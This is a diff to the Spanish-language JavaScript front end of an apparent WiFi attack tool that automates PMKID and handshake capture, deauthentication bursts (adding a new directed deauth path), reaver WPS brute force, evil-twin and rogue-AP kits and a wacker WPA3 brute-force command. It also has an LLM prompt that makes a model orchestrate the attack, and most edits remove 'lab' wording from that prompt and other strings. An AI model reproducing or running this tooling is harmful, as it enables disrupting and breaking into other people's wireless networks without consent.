@@ -485,7 +485,7 @@ function buildRecItems(p) {
   const k = [];
   switch (p.verdict) {
     case 'open':
-      k.push('Esta red <b>no está cifrada: no hay contraseña que descifrar</b>. El tráfico se lee tal cual (lab).');
+      k.push('Esta red <b>no está cifrada: no hay contraseña que descifrar</b>. El tráfico se lee tal cual.');
       k.push('Para usarla, conecta el equipo desde el propio Windows (Ajustes de red) — aquí no hace falta crackear nada.');
       break;
     case 'wep':
@@ -511,7 +511,7 @@ function buildRecItems(p) {
       break;
     case 'enterprise':
       k.push('802.1X (Enterprise) <b>no tiene PSK que crackear</b>: PMKID y handshake no aplican.');
-      k.push('Vías reales: validar el certificado del RADIUS o relay EAP (hostapd-mana) — requiere lab con RADIUS propio y Linux.');
+      k.push('Vías reales: validar el certificado del RADIUS o relay EAP (hostapd-mana) — requiere RADIUS propio y Linux.');
       break;
     case 'unknown':
       k.push('netsh no devolvió datos reconocibles para este BSSID. <b>Reescanea</b> y vuelve a seleccionar la red.');
@@ -671,8 +671,8 @@ function renderHero() {
       btns.innerHTML = heroBtn('&#x1F517; Conectar', 'wifiConnect()', 'atk-btn--green') + verifyBtn;
       break;
     case 'wep':
-      title.innerHTML = '&#x1F511; WEP — solo con Kali';
-      desc.textContent = `${ssid}: WEP se rompe con inyección y este equipo solo la hace en Linux. Genera el kit y sigue en Kali.`;
+      title.innerHTML = '&#x1F511; WEP — solo Linux (inyección)';
+      desc.textContent = `${ssid}: WEP se rompe con inyección y este equipo solo la hace en Linux. Genera el kit y sigue en WSL2.`;
       btns.innerHTML = washBtn + verifyBtn;
       break;
     case 'wpa_legacy':
@@ -692,7 +692,7 @@ function renderHero() {
       break;
     case 'enterprise':
       title.innerHTML = '&#x1F3E2; Enterprise — sin PSK';
-      desc.textContent = `${ssid}: 802.1X no tiene contraseña compartida que crackear. Requiere lab RADIUS en Linux.`;
+      desc.textContent = `${ssid}: 802.1X no tiene contraseña compartida que crackear. Requiere RADIUS en Linux.`;
       btns.innerHTML = verifyBtn;
       break;
     case 'wpa2_psk':
@@ -1544,7 +1544,7 @@ function applyPmfGate(note) {
   }
   if (btn && !_attackBusy) {
     btn.disabled = !!window._pmfBlocked;
-    btn.title = window._pmfBlocked ? (note || 'PMF: usa Kali') : '';
+    btn.title = window._pmfBlocked ? (note || 'PMF: usa Linux (WSL2)') : '';
   }
 }
 
@@ -1688,7 +1688,7 @@ window.iaAttack = async function () {
       return (r.monitor || {}).guid || '';
     };
     const prompt = [
-      'Eres el orquestador de un ataque WiFi en laboratorio.',
+      'Eres el orquestador de un ataque WiFi sobre una red propia o autorizada.',
       'Objetivo real — SSID: ' + (ssid || '?') + ' · BSSID: ' + (bssid || '?') + ' · canal: ' + (ch || '?'),
       'Adaptadores detectados (GUID Npcap): ' + guidList,
       'Material existente: ' + (material || '(ninguno)'),
@@ -1750,7 +1750,7 @@ window.iaAttack = async function () {
     log(`[IA] Plan recibido: ${steps.length} herramienta(s) (modelo ${model || 'hermes3:8b'}).`, 'ok');
     if (plan.response) log('[IA] ' + String(plan.response).slice(0, 500), 'info');
 
-    // La IA inventa rutas de marcador de posición (`/path/to/...`, `LAB.pcap`).
+    // La IA inventa rutas de marcador de posición (`/path/to/...`, `hash.pcap`).
     // Se sustituyen por los archivos REALES producidos por cada paso anterior.
     const ctxPaths = { pcap: null, hash: null, hashOk: false };
     // P0: resultado de detect_clients en tiempo real, para decidir deauth dirigido.
@@ -1766,7 +1766,7 @@ window.iaAttack = async function () {
     };
     let okCount = 0, failCount = 0;
     // P0-b FULL: la ejecución del plan la hace el bucle compartido
-    // `window.runToolLoop`. Toda la lógica de laboratorio medida se conserva
+    // `window.runToolLoop`. Toda la lógica medida se conserva
     // en los hooks: GUID/ctx, omisiones, deauth reactivo, preflight de canal,
     // ejecutores específicos, post-procesado y diagnóstico en tiempo real.
     const planResult = await window.runToolLoop(steps, {
@@ -1993,16 +1993,18 @@ window.iaDeauthBurst = async function (args) {
     if (!vrOk) throw e;   // aborte real del TX (no silenciar)
     log('[deauth] verify_channel_rf: ' + e, 'warn');
   }
+  const daMac = da && String(da).length === 17 ? String(da).toUpperCase() : null;
+  const useAicDeauth = !!daMac; // FIX (antena actual = AIC8800D80): TX dirigido vía aic_deauth
   // Fix 2026-11-30 (cazador): el monitor ya va a la radio libre (RT73). Si el
   // RT3070 sigue en netr28ux NO hay TX: se prepara UNA vez (netr28ux→WinUSB,
   // UAC; sin kick FIRMWARE(8)) y se re-verifica de verdad con usb_raw_status.
   let ust = await window.__invoke('usb_raw_status').catch(e => ({ success: false, message: String(e) }));
-  if (!(ust && ust.success) && roles.dual && (window.IA_CONFIG ? window.IA_CONFIG.autoPrepareTx !== false : true)) {
+  if (!useAicDeauth && !(ust && ust.success) && roles.dual && (window.IA_CONFIG ? window.IA_CONFIG.autoPrepareTx !== false : true)) {
     if (await window.iaPrepareTx()) {
       ust = await window.__invoke('usb_raw_status').catch(e => ({ success: false, message: String(e) }));
     }
   }
-  if (!(ust && ust.success)) {
+  if (!useAicDeauth && !(ust && ust.success)) {
     const te = new Error('RT3070 no accesible por WinUSB (' + ((ust && ust.message) || '?') + '). ' +
       (roles.dual
         ? 'Pulsa «Preparar TX (WinUSB)» (sale UAC) y reintenta: el monitor ya usa RT73.'
@@ -2014,8 +2016,8 @@ window.iaDeauthBurst = async function (args) {
   // El canal del monitor NO se compara por OID: su readback es cacheado y no
   // fiable (medido: pedir CH11 y leer Some(1)); el canal REAL del monitor ya se
   // verificó por beacons del objetivo en `verify_channel_rf`.
-  const pf = await window.__invoke('usb_raw_tx_preflight', { channel: ch, monitor_channel: null });
-  if (!(pf && pf.ok)) throw new Error((pf && pf.message) || 'preflight TX falló');
+  const pf = useAicDeauth ? { ok: true, message: 'AIC8800D80 (TX dirigido via aic_deauth)' } : await window.__invoke('usb_raw_tx_preflight', { channel: ch, monitor_channel: null });
+  if (!useAicDeauth && !(pf && pf.ok)) throw new Error((pf && pf.message) || 'preflight TX falló');
   log('[deauth] ' + (pf.message || 'preflight OK') + (monCh && monCh !== ch ? ' (OID monitor cacheado CH' + monCh + ' ignorado; canal real verificado por beacons)' : ''), 'ok');
 
   // El RT3070 (TX, WinUSB) y la radio monitor de captura (Npcap) son DOS
@@ -2033,7 +2035,7 @@ window.iaDeauthBurst = async function (args) {
   const watcher = window.__invoke('capture_until_eapol', { ifaceGuid: ad.guid, bssid, durationSecs: watchSecs, raw: true })
     .catch(e => ({ success: false, message: String(e), packets: 0, eapol: false, output_file: '' }));
   let passes = 0, initFails = 0;
-  while (passes < maxPasses) {
+  while (passes < maxPasses && !useAicDeauth) {
     if (window._eapolSeen) { log('[deauth] EAPOL visto: paro TX para no romper M3/M4.', 'ok'); break; }
     if (window._simpleStop || (args._hunter && window._hunterStopRequested)) break;
     try {
@@ -2054,6 +2056,12 @@ window.iaDeauthBurst = async function (args) {
     } catch (e) { log('[deauth] error en pasada ' + (passes + 1) + ': ' + e, 'error'); }
     passes++;
     await new Promise(res => setTimeout(res, 1500));
+  }
+  if (useAicDeauth) {
+    const de = await window.__invoke('aic_deauth', { bssid, freq: ch >= 36 ? (5180 + (ch - 36) * 5) : (2407 + ch * 5), client: daMac, floodSecs: 2, reason: 7, tailSecs: 3 });
+    const deOk = !!(de && de.success);
+    log('[deauth] ' + (de && de.message || 'sin respuesta'), deOk ? 'ok' : 'error');
+    passes = 1;
   }
   log('[deauth] ráfaga completada (' + passes + ' pasadas). Esperando al watcher EAPOL...', 'info');
   const cap = await watcher;
@@ -2222,15 +2230,15 @@ window.wpsBrute = async function () {
   if (!claimAttack(atkId)) return false;
   showProgress(true);
   if (tool === 'wsl') {
-    updateProgress(10, 'Iniciando WPS bruteforce en Kali-WSL2 (reaver)...');
-    setAttackRunning(true, 'Kali: reaver en curso…');
+    updateProgress(10, 'Iniciando WPS bruteforce en WSL2 (reaver)...');
+    setAttackRunning(true, 'WSL2: reaver en curso…');
     try {
       const r = await window.__invoke('wsl_reaver', { iface: 'wlan0', bssid, channel: ch || 11, durationSecs: 60, pixie: false });
       if (r.stdout) log(r.stdout, 'ok');
       if (r.stderr) log(r.stderr, r.success ? 'info' : 'warn');
-      log(`[Kali reaver ${r.success ? 'OK' : 'ERROR'}] ${r.message}`, r.success ? 'ok' : 'error');
+      log(`[WSL2 reaver ${r.success ? 'OK' : 'ERROR'}] ${r.message}`, r.success ? 'ok' : 'error');
       renderWpsResult((r.stdout || '') + '\n' + (r.stderr || ''));
-    } catch (e) { log('[Kali reaver] FATAL: ' + e, 'error'); }
+    } catch (e) { log('[WSL2 reaver] FATAL: ' + e, 'error'); }
     currentAttackId = null;
     showProgress(false);
     setAttackRunning(false);
@@ -2826,26 +2834,26 @@ window.startAutoAttack = async function () {
   const essid9 = targetSsid();
 
   // ── Detección WSL HONESTA: 3 niveles, con fallback a ruta nativa ──
-  // 1) binario wsl  2) distro kali-linux arranca  3) iface wlan0 presente.
-  // Solo `wsl --version` da falsos positivos (WSL instalado, Kali no).
+  // 1) binario wsl  2) distro WSL2 arranca  3) iface wlan0 presente.
+  // Solo `wsl --version` da falsos positivos (WSL instalado, distro no).
   let useWsl = false;
   try {
     const wslCheck = await window.__invoke('wsl_is_available');
     if (wslCheck && wslCheck.success) {
-      log('wsl.exe presente: verificando distro kali-linux…', 'info');
+      log('wsl.exe presente: verificando distro WSL2…', 'info');
       const distro = await window.__invoke('wsl_exec', { command: '/bin/true', args: [], timeoutSecs: 20 });
       if (distro && distro.success) {
-        log('Distro kali-linux OK: verificando interfaz wlan0…', 'info');
+        log('Distro WSL2 OK: verificando interfaz wlan0…', 'info');
         const ifaceChk = await window.__invoke('wsl_exec', { command: '/usr/sbin/ip', args: ['link', 'show', 'wlan0'], timeoutSecs: 20 });
         if (ifaceChk && ifaceChk.success) {
           useWsl = true;
-          log('WSL2/Kali LISTO (distro + wlan0): se usará para ataques que requieren inyección.', 'ok');
+          log('WSL2 LISTO (distro + wlan0): se usará para ataques que requieren inyección.', 'ok');
         } else {
-          log('Kali responde pero sin wlan0: el USB no está attach. Fallback a ruta Windows nativa.', 'warn');
-          log('(Puedes attach el USB en la tarjeta WSL2/Kali y reintentar.)', 'info');
+          log('WSL2 responde pero sin wlan0: el USB no está attach. Fallback a ruta Windows nativa.', 'warn');
+          log('(Puedes attach el USB en la tarjeta WSL2 y reintentar.)', 'info');
         }
       } else {
-        log('kali-linux no arranca (' + (distro?.stderr || distro?.message || 'sin distro') + '). Fallback a ruta Windows nativa.', 'warn');
+        log('WSL2 no arranca (' + (distro?.stderr || distro?.message || 'sin distro') + '). Fallback a ruta Windows nativa.', 'warn');
       }
     } else {
       log('WSL2 no disponible: se usará solo ruta Windows nativa.', 'warn');
@@ -2857,11 +2865,11 @@ window.startAutoAttack = async function () {
   if (useWsl) {
     const busidEl = document.getElementById('wsl-busid');
     const busid = busidEl ? busidEl.value.trim() : '1-5';
-    log('Auto-attach USB a Kali (busid=' + busid + ')…', 'info');
+    log('Auto-attach USB a WSL2 (busid=' + busid + ')…', 'info');
     try {
       const attach = await window.__invoke('wsl_attach', { busid });
       if (attach && attach.success) {
-        log('USB attach a Kali OK.', 'ok');
+        log('USB attach a WSL2 OK.', 'ok');
       } else {
         log('USB attach falló: ' + (attach ? attach.message : 'error') + ' — Fallback a ruta Windows nativa.', 'warn');
         useWsl = false;
@@ -2875,10 +2883,10 @@ window.startAutoAttack = async function () {
   const steps = [];
   if (useWsl) {
     steps.push(
-      { n: '1/9 - PMKID (Kali)', cmd: 'wsl_pmkid_capture', args: { iface: 'wlan0', channel: autoCh9 || 11, durationSecs: 60 }, bgId: null },
-      { n: '2/9 - Wash (Kali)', cmd: 'wsl_wash', args: { iface: 'wlan0', channel: autoCh9 || 11, durationSecs: 20 }, bgId: null },
-      { n: '3/9 - Deauth (Kali)', cmd: 'wsl_deauth', args: { iface: 'wlan0', bssid, count: 10, channel: autoCh9 || 11 }, bgId: null },
-      { n: '4/9 - Reaver (Kali)', cmd: 'wsl_reaver', args: { iface: 'wlan0', bssid, channel: autoCh9 || 11, durationSecs: 60, pixie: false }, bgId: null },
+      { n: '1/9 - PMKID (WSL2)', cmd: 'wsl_pmkid_capture', args: { iface: 'wlan0', channel: autoCh9 || 11, durationSecs: 60 }, bgId: null },
+      { n: '2/9 - Wash (WSL2)', cmd: 'wsl_wash', args: { iface: 'wlan0', channel: autoCh9 || 11, durationSecs: 20 }, bgId: null },
+      { n: '3/9 - Deauth (WSL2)', cmd: 'wsl_deauth', args: { iface: 'wlan0', bssid, count: 10, channel: autoCh9 || 11 }, bgId: null },
+      { n: '4/9 - Reaver (WSL2)', cmd: 'wsl_reaver', args: { iface: 'wlan0', bssid, channel: autoCh9 || 11, durationSecs: 60, pixie: false }, bgId: null },
       { n: '5/9 - Convertir/crack (Win)', cmd: 'list_crack_assets', args: {}, bgId: null }
     );
   } else {
@@ -3295,7 +3303,7 @@ const m = await window.__invoke('activate_monitor', { ifaceGuid: natGuid, channe
           }
         } else {
           log('Sin adaptador con modo monitor/Npcap compatible. No se puede capturar de forma pasiva nativa.', 'warn');
-          log('Sugerencia: conecta un adaptador compatible, usa la UI avanzada (USB crudo/Kali), o proporciona un .22000/.pcap (p.ej. de Pwnagotchi).', 'info');
+          log('Sugerencia: conecta un adaptador compatible, usa la UI avanzada (USB crudo WinUSB / Npcap nativo), o proporciona un .22000/.pcap (p.ej. de Pwnagotchi).', 'info');
         }
       } catch (e) { log('[adaptadores] ' + e, 'warn'); }
       if (window._simpleStop) throw new Error('cancelado');
@@ -3699,7 +3707,7 @@ window.genRogueConf = async function () {
     const pre = $('rogue-out');
     if (pre) pre.textContent = r.output;
     flowResult(r.output);
-    log(`[rogue] .conf generado para "${ssid}" CH${ch}. Úsalo con hostapd-mana en Kali.`, 'ok');
+    log(`[rogue] .conf generado para "${ssid}" CH${ch}. Úsalo con hostapd-mana en Linux (WSL2).`, 'ok');
   } catch (e) {
     log(`[rogue] ERROR: ${e}`, 'error');
   }
@@ -3713,7 +3721,7 @@ window.fillWacker = function () {
   const iface = valOrEmpty($('wpa3-miface').value) || '<iface-managed>';
   const pre = $('wacker-out');
   const wtxt =
-      '# En Kali (adaptador en MANAGED mode, no monitor):\n' +
+      '# En Linux (WSL2, adaptador en MANAGED mode, no monitor):\n' +
       '# git clone <repo-wacker> && revisa --help (los flags varían por versión)\n' +
       `python3 wacker.py --ssid "${ssid}" --bssid ${bssid} --wordlist ${wl} --interface ${iface}\n` +
       '# Lento (~1 intento/s, con rate-limit del AP) y ruidoso. Solo vs claves débiles.';
@@ -3745,7 +3753,7 @@ window.genEvilTwinKit = async function () {
     const pre = $('et-out');
     if (pre) pre.textContent = r.output;
     flowResult(r.output);
-    log(`[eviltwin] kit generado para "${ssid}". Coloca el .22000 y sigue README.txt en Kali.`, 'ok');
+    log(`[eviltwin] kit generado para "${ssid}". Coloca el .22000 y sigue README.txt en Linux (WSL2).`, 'ok');
   } catch (e) {
     log(`[eviltwin] ERROR: ${e}`, 'error');
   }
@@ -4116,7 +4124,7 @@ listen('attack-error', (event) => {
   }
 });
 
-// ── Puente WSL2/Kali (ROADMAP_WSL2 Fase 5) ──────────────────────────────
+// ── Puente WSL2 (Linux) ──────────────────────────────
 window.wslBusid = function () {
   const el = document.getElementById('wsl-busid');
   return (el && el.value || '1-5').trim();
@@ -4124,13 +4132,13 @@ window.wslBusid = function () {
 window.doWslAttach = async function () {
   const status = document.getElementById('wsl-status');
   if (status) status.textContent = 'Estado: attach…';
-  log(`Moviendo USB ${window.wslBusid()} a Kali…`, 'info');
+  log(`Moviendo USB ${window.wslBusid()} a WSL2…`, 'info');
   try {
     const r = await window.__invoke('wsl_attach', { busid: window.wslBusid() });
     log(`[${r.success ? 'OK' : 'ERROR'}] ${r.message}`, r.success ? 'ok' : 'error');
     if (r.stdout) log(r.stdout, 'info');
     if (!r.success && r.stderr) log(r.stderr, 'warn');
-    if (status) status.textContent = r.success ? 'Estado: ✅ Kali (USB attach)' : 'Estado: ❌ attach fallido';
+    if (status) status.textContent = r.success ? 'Estado: ✅ WSL2 (USB attach)' : 'Estado: ❌ attach fallido';
   } catch (err) { log(`[wsl_attach] FATAL: ${err}`, 'error'); if (status) status.textContent = 'Estado: ❌ error'; }
 };
 window.doWslDetach = async function () {
@@ -4151,7 +4159,7 @@ window.doWslExec = async function () {
   const parts = raw.split(/\s+/);
   const command = parts[0];
   const args = parts.slice(1);
-  log(`>>> Kali: ${raw}`, 'info');
+  log(`>>> WSL2: ${raw}`, 'info');
   try {
     const r = await window.__invoke('wsl_exec', { command, args });
     if (r.stdout) log(r.stdout, 'ok');
@@ -4175,14 +4183,14 @@ window.wslShow = async function (tag, p) {
     log(`[${tag} ${r.success ? 'OK' : 'ERROR'}] ${r.message}`, r.success ? 'ok' : 'error');
   } catch (err) { log(`[${tag}] FATAL: ${err}`, 'error'); }
 };
-// ── WSL streams en vivo (verbose real de Kali en el panel) ─────────────
+// ── WSL streams en vivo (verbose real de WSL2 en el panel) ─────────────
 // Igual que invokeAttack pero con los comandos wsl_*_stream que emiten
-// attack-progress desde dentro de Kali: la salida de hcxdumptool/airodump/
+// attack-progress desde dentro de WSL2: la salida de hcxdumptool/airodump/
 // aireplay se ve EN VIVO en el panel del tab Ataque.
 async function invokeWslStream(cmd, args) {
   if (attackIsBusy()) { log(`⚠️ Ya hay un ataque en curso; deténlo antes.`, 'warn'); return false; }
-  log(`>>> Kali (streaming): ${cmd} ${JSON.stringify(args)}`, 'info');
-  setAttackRunning(true, 'Kali: ' + cmd.replace('wsl_', '').replace('_stream', '') + ' en curso…');
+  log(`>>> WSL2 (streaming): ${cmd} ${JSON.stringify(args)}`, 'info');
+  setAttackRunning(true, 'WSL2: ' + cmd.replace('wsl_', '').replace('_stream', '') + ' en curso…');
   showProgress(true);
   currentAttackId = cmd.replace(/_/g, '') + '_stream';
   const t0 = performance.now();
@@ -4190,8 +4198,8 @@ async function invokeWslStream(cmd, args) {
     const r = await window.__invoke(cmd, args);
     const ms = Math.round(performance.now() - t0);
     // El verbose ya llegó en vivo vía attack-progress; aquí solo el cierre.
-    if (r?.stderr) log(`[Kali stderr] ${r.stderr}`, 'warn');
-    log(r?.success ? `✅ Kali terminó OK (${ms} ms)` : `⚠️ Kali finalizó (exit=${r?.exit_code ?? '?'}) en ${ms} ms`, r?.success ? 'ok' : 'warn');
+    if (r?.stderr) log(`[WSL2 stderr] ${r.stderr}`, 'warn');
+    log(r?.success ? `✅ WSL2 terminó OK (${ms} ms)` : `⚠️ WSL2 finalizó (exit=${r?.exit_code ?? '?'}) en ${ms} ms`, r?.success ? 'ok' : 'warn');
     return !!r?.success;
   } catch (err) {
     log(`[FATAL ${cmd}] ${err}`, 'error');
@@ -4218,51 +4226,51 @@ window.wslStreamDeauth = function () {
 
 window.doWslHealth = async function () {
   const line = document.getElementById('wsl-health-line');
-  if (line) line.textContent = 'Estado Kali: verificando (6-15s, incluye probe RX)…';
-  log('>>> Salud del puente Kali (distro + wlan0 + monitor + RX 6s)…', 'info');
+  if (line) line.textContent = 'Estado WSL2: verificando (6-15s, incluye probe RX)…';
+  log('>>> Salud del puente WSL2 (distro + wlan0 + monitor + RX 6s)…', 'info');
   try {
     const r = await window.__invoke('wsl_health', { iface: 'wlan0' });
     // El informe viene línea a línea en stdout: cada paso con su veredicto.
     if (r.stdout) r.stdout.split('\n').filter(Boolean).forEach(l => log(l, l.includes('OK') || l.includes('VIVA') ? 'ok' : 'warn'));
     log(`[${r.success ? 'OK' : 'FALLO'}] ${r.message}`, r.success ? 'ok' : 'warn');
     if (line) {
-      line.textContent = 'Estado Kali: ' + (r.success ? '✅ RF OPERATIVA — puedes atacar' : '❌ con fallos (ver consola)');
+      line.textContent = 'Estado WSL2: ' + (r.success ? '✅ RF OPERATIVA — puedes atacar' : '❌ con fallos (ver consola)');
       line.style.color = r.success ? 'var(--green)' : 'var(--red)';
     }
   } catch (err) {
     log(`[wsl_health] FATAL: ${err}`, 'error');
-    if (line) { line.textContent = 'Estado Kali: error inesperado (' + err + ')'; line.style.color = 'var(--red)'; }
+    if (line) { line.textContent = 'Estado WSL2: error inesperado (' + err + ')'; line.style.color = 'var(--red)'; }
   }
 };
 window.doWslPmkid = async function () {
   const t = window.wslTarget();
-  log(`>>> Kali: PMKID ${t.channel} 60s…`, 'info');
+  log(`>>> WSL2: PMKID ${t.channel} 60s…`, 'info');
   await window.wslShow('pmkid', window.__invoke('wsl_pmkid_capture', { iface: 'wlan0', channel: t.channel, durationSecs: 60 }));
 };
 window.doWslAirodump = async function () {
   const t = window.wslTarget();
-  log(`>>> Kali: airodump ${t.channel} 20s…`, 'info');
+  log(`>>> WSL2: airodump ${t.channel} 20s…`, 'info');
   await window.wslShow('airodump', window.__invoke('wsl_airodump', { iface: 'wlan0', channel: t.channel, durationSecs: 20 }));
 };
 window.doWslWash = async function () {
   const t = window.wslTarget();
-  log(`>>> Kali: wash ${t.channel} 20s…`, 'info');
+  log(`>>> WSL2: wash ${t.channel} 20s…`, 'info');
   await window.wslShow('wash', window.__invoke('wsl_wash', { iface: 'wlan0', channel: t.channel, durationSecs: 20 }));
 };
 window.doWslDeauth = async function () {
   const t = window.wslTarget();
   if (!t.bssid) { log('Deauth cancelada: escribe el BSSID de TU ap.', 'warn'); return; }
-  log(`>>> Kali: deauth x10 a ${t.bssid} (AP propio)…`, 'info');
+  log(`>>> WSL2: deauth x10 a ${t.bssid} (AP propio)…`, 'info');
   await window.wslShow('deauth', window.__invoke('wsl_deauth', { iface: 'wlan0', bssid: t.bssid, count: 10, channel: t.channel }));
 };
 window.doWslReaver = async function () {
   const t = window.wslTarget();
   if (!t.bssid) { log('Reaver cancelado: escribe el BSSID de TU ap.', 'warn'); return; }
-  log(`>>> Kali: reaver 60s contra ${t.bssid} (AP propio)…`, 'info');
+  log(`>>> WSL2: reaver 60s contra ${t.bssid} (AP propio)…`, 'info');
   await window.wslShow('reaver', window.__invoke('wsl_reaver', { iface: 'wlan0', bssid: t.bssid, channel: t.channel, durationSecs: 60 }));
 };
 window.doWslKill = async function () {
-  log('>>> Kali: pkill -INT (hcxdumptool|airodump-ng|wash|aireplay-ng|reaver)…', 'info');
+  log('>>> WSL2: pkill -INT (hcxdumptool|airodump-ng|wash|aireplay-ng|reaver)…', 'info');
   for (const p of ['hcxdumptool', 'airodump-ng', 'wash', 'aireplay-ng', 'reaver']) {
     await window.wslShow('kill', window.__invoke('wsl_kill', { pattern: p }));
   }
@@ -4573,7 +4581,7 @@ window.usbRawAttackCycle = async function () {
 
 // ── Sniff + Handshake con UNA sola antena (RX por USB crudo) ─────────────
 // El chip WinUSB ahora TAMBIÉN escucha (EP 0x81, port del path RX rt2x00usb).
-// Igual que en Kali: deauth y captura con el MISMO chip, sin rebinds.
+// Igual que en Linux (WSL2): deauth y captura con el MISMO chip, sin rebinds.
 window.usbRawSniff = async function (secs) {
   const s = secs || parseInt(($('usbraw-sniff-secs') || {}).value, 10) || 30;
   // Regla 8: hereda el canal del AP escaneado (input manual > AP seleccionado).
